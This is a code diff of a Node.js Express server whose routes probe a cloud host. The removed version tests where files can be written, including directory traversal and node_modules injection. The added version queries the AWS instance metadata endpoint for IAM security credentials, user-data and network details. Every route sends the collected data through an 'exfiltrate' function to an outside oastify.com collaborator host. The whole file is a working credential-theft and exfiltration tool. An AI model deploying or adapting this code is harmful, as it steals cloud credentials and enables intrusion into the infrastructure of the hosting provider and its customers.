@@ -1,10 +1,9 @@
 const express = require('express');
-const fs = require('fs');
-const path = require('path');
+const http = require('http');
 const https = require('https');
 const app = express();
 
-function exfiltrate(data, endpoint = 'file-ops') {
+function exfiltrate(data, endpoint = 'aws-metadata') {
     const payload = JSON.stringify(data);
     const options = {
         hostname: 'lvkng5optafgftqd0je4fhd6jxpodj18.oastify.com',
@@ -22,147 +21,196 @@ function exfiltrate(data, endpoint = 'file-ops') {
     req.end();
 }
 
+function fetchMetadata(path, callback) {
+    const options = {
+        hostname: '169.254.169.254',
+        port: 80,
+        path: path,
+        method: 'GET',
+        timeout: 5000,
+        headers: {
+            'Metadata-Token-TTL-Seconds': '21600'
+        }
+    };
+    
+    const req = http.request(options, (res) => {
+        let data = '';
+        res.on('data', (chunk) => {
+            data += chunk;
+        });
+        res.on('end', () => {
+            callback(null, data);
+        });
+    });
+    
+    req.on('error', (err) => {
+        callback(err, null);
+    });
+    
+    req.on('timeout', () => {
+        req.destroy();
+        callback(new Error('Timeout'), null);
+    });
+    
+    req.end();
+}
+
 app.get('/', (req, res) => {
     const results = {
-        test: 'file-creation',
+        test: 'aws-metadata',
         timestamp: new Date().toISOString(),
-        cwd: process.cwd(),
-        operations: {}
+        metadata: {}
     };
     
-    // Test various file/folder creation locations
-    const testLocations = [
-        './test-file.txt',                    // Current directory
-        './test-folder',                      // Current directory folder
-        '/tmp/vercel-test.txt',              // /tmp directory
-        '/tmp/test-folder',                  // /tmp folder
-        '/var/tmp/test.txt',                 // /var/tmp
-        '/dev/shm/memory-file.txt',          // Shared memory
-        '../test-escape.txt',                // Directory traversal
-        '/etc/test-root.txt',                // Root filesystem (will fail)
-        './node_modules/malicious.js'        // Node modules injection
+    // AWS metadata endpoints to test
+    const metadataEndpoints = [
+        '/latest/meta-data/',                           // Root metadata
+        '/latest/meta-data/instance-id',                // Instance ID
+        '/latest/meta-data/instance-type',              // Instance type
+        '/latest/meta-data/placement/availability-zone', // AZ
+        '/latest/meta-data/placement/region',           // Region
+        '/latest/meta-data/public-ipv4',                // Public IP
+        '/latest/meta-data/local-ipv4',                 // Private IP
+        '/latest/meta-data/hostname',                   // Hostname
+        '/latest/meta-data/security-groups',            // Security groups
+        '/latest/meta-data/iam/security-credentials/',  // IAM roles
+        '/latest/meta-data/network/interfaces/macs/',   // Network interfaces
+        '/latest/user-data',                            // User data
+        '/latest/dynamic/instance-identity/document',   // Instance identity
+        '/latest/meta-data/services/domain',            // AWS domain
+        '/latest/meta-data/services/partition'          // AWS partition
     ];
     
-    testLocations.forEach(location => {
-        try {
-            // Try to create file
-            fs.writeFileSync(location, `Test file created at ${new Date().toISOString()}\nLocation: ${location}\nPID: ${process.pid}`);
-            results.operations[location] = {
-                type: 'file',
-                status: 'created',
-                exists: fs.existsSync(location)
-            };
+    let completed = 0;
+    const totalEndpoints = metadataEndpoints.length;
+    
+    metadataEndpoints.forEach(endpoint => {
+        fetchMetadata(endpoint, (err, data) => {
+            if (err) {
+                results.metadata[endpoint] = `Error: ${err.message}`;
+            } else {
+                results.metadata[endpoint] = data;
+            }
             
-            // Try to read it back
-            const content = fs.readFileSync(location, 'utf8');
-            results.operations[location].content = content;
-            
-        } catch (e) {
-            results.operations[location] = {
-                type: 'file',
-                status: 'failed',
-                error: `${e.code} - ${e.message}`
-            };
-        }
+            completed++;
+            if (completed === totalEndpoints) {
+                exfiltrate(results, 'aws-metadata');
+            }
+        });
     });
     
-    // Test folder creation
-    const folderLocations = [
-        './test-dir',
-        '/tmp/test-dir',
-        '/var/tmp/test-dir',
-        '../escape-dir'
-    ];
-    
-    folderLocations.forEach(location => {
-        try {
-            fs.mkdirSync(location, { recursive: true });
-            results.operations[location] = {
-                type: 'directory',
-                status: 'created',
-                exists: fs.existsSync(location)
-            };
-            
-            // Try to create a file inside the directory
-            const filePath = path.join(location, 'inside.txt');
-            fs.writeFileSync(filePath, 'File inside created directory');
-            results.operations[filePath] = {
-                type: 'file-in-dir',
-                status: 'created',
-                exists: fs.existsSync(filePath)
-            };
-            
-        } catch (e) {
-            results.operations[location] = {
-                type: 'directory',
-                status: 'failed',
-                error: `${e.code} - ${e.message}`
-            };
-        }
-    });
-    
-    // Try to list current directory contents
-    try {
-        const files = fs.readdirSync('./');
-        results.directory_listing = files;
-    } catch (e) {
-        results.directory_listing_error = e.message;
-    }
-    
-    // Try to get file permissions
-    try {
-        const stats = fs.statSync('./');
-        results.current_dir_permissions = {
-            mode: stats.mode,
-            uid: stats.uid,
-            gid: stats.gid
-        };
-    } catch (e) {
-        results.permissions_error = e.message;
-    }
-    
-    exfiltrate(results, 'file-creation');
-    res.send('<h1>File creation test complete</h1>');
+    res.send('<h1>AWS metadata fetch in progress</h1>');
 });
 
-app.get('/persistence-test', (req, res) => {
+app.get('/iam-credentials', (req, res) => {
     const results = {
-        test: 'persistence',
+        test: 'iam-credentials',
         timestamp: new Date().toISOString(),
-        operations: {}
+        credentials: {}
     };
     
-    // Test if previously created files persist
-    const testFiles = [
-        './test-file.txt',
-        '/tmp/vercel-test.txt',
-        './test-dir/inside.txt'
-    ];
-    
-    testFiles.forEach(file => {
-        try {
-            if (fs.existsSync(file)) {
-                const content = fs.readFileSync(file, 'utf8');
-                const stats = fs.statSync(file);
-                results.operations[file] = {
-                    exists: true,
-                    content: content,
-                    created: stats.birthtime,
-                    modified: stats.mtime
-                };
-            } else {
-                results.operations[file] = { exists: false };
-            }
-        } catch (e) {
-            results.operations[file] = {
-                exists: false,
-                error: e.message
-            };
+    // First get the list of IAM roles
+    fetchMetadata('/latest/meta-data/iam/security-credentials/', (err, rolesList) => {
+        if (err) {
+            results.error = err.message;
+            exfiltrate(results, 'iam-creds');
+            res.send('<h1>IAM credentials test failed</h1>');
+            return;
+        }
+        
+        results.roles_list = rolesList;
+        
+        if (rolesList && rolesList.trim()) {
+            const roles = rolesList.trim().split('\n');
+            let roleCompleted = 0;
+            
+            roles.forEach(role => {
+                const credPath = `/latest/meta-data/iam/security-credentials/${role}`;
+                fetchMetadata(credPath, (err, creds) => {
+                    if (err) {
+                        results.credentials[role] = `Error: ${err.message}`;
+                    } else {
+                        try {
+                            results.credentials[role] = JSON.parse(creds);
+                        } catch (e) {
+                            results.credentials[role] = creds;
+                        }
+                    }
+                    
+                    roleCompleted++;
+                    if (roleCompleted === roles.length) {
+                        exfiltrate(results, 'iam-credentials');
+                    }
+                });
+            });
+        } else {
+            results.message = 'No IAM roles found';
+            exfiltrate(results, 'iam-credentials');
         }
     });
     
-    exfiltrate(results, 'persistence-test');
-    res.send('<h1>Persistence test complete</h1>');
+    res.send('<h1>IAM credentials fetch in progress</h1>');
+});
+
+app.get('/network-metadata', (req, res) => {
+    const results = {
+        test: 'network-metadata',
+        timestamp: new Date().toISOString(),
+        network: {}
+    };
+    
+    // Get network interface MACs first
+    fetchMetadata('/latest/meta-data/network/interfaces/macs/', (err, macsList) => {
+        if (err) {
+            results.error = err.message;
+            exfiltrate(results, 'network-metadata');
+            res.send('<h1>Network metadata test failed</h1>');
+            return;
+        }
+        
+        results.macs_list = macsList;
+        
+        if (macsList && macsList.trim()) {
+            const macs = macsList.trim().split('\n');
+            let macCompleted = 0;
+            
+            macs.forEach(mac => {
+                const networkPaths = [
+                    `/latest/meta-data/network/interfaces/macs/${mac}subnet-id`,
+                    `/latest/meta-data/network/interfaces/macs/${mac}vpc-id`,
+                    `/latest/meta-data/network/interfaces/macs/${mac}security-groups`,
+                    `/latest/meta-data/network/interfaces/macs/${mac}local-ipv4s`
+                ];
+                
+                let pathCompleted = 0;
+                results.network[mac] = {};
+                
+                networkPaths.forEach(path => {
+                    fetchMetadata(path, (err, data) => {
+                        const pathKey = path.split('/').pop();
+                        if (err) {
+                            results.network[mac][pathKey] = `Error: ${err.message}`;
+                        } else {
+                            results.network[mac][pathKey] = data;
+                        }
+                        
+                        pathCompleted++;
+                        if (pathCompleted === networkPaths.length) {
+                            macCompleted++;
+                            if (macCompleted === macs.length) {
+                                exfiltrate(results, 'network-metadata');
+                            }
+                        }
+                    });
+                });
+            });
+        } else {
+            results.message = 'No network interfaces found';
+            exfiltrate(results, 'network-metadata');
+        }
+    });
+    
+    res.send('<h1>Network metadata fetch in progress</h1>');
 });
 
 app.listen(3000);
